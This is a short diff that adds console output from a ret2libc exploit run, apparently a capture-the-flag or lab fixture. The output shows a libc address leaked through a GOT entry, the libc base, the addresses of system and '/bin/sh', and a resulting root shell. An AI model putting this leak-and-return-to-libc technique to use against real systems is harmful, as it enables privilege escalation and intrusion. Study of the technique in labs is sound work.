@@ -1,0 +1,6 @@
+[*] puts@plt=0x8048460  __libc_start_main@got=0x804a024  main=0x8048618
+[*] leak(__libc_start_main)=0xf7ce3cf0  libc_base=0xf7cbf000
+[*] system=0xf7d0f420  /bin/sh=0xf7e82de8
+PWNED_RET2LIBC3
+uid=0(root) gid=0(root) groups=0(root)
+
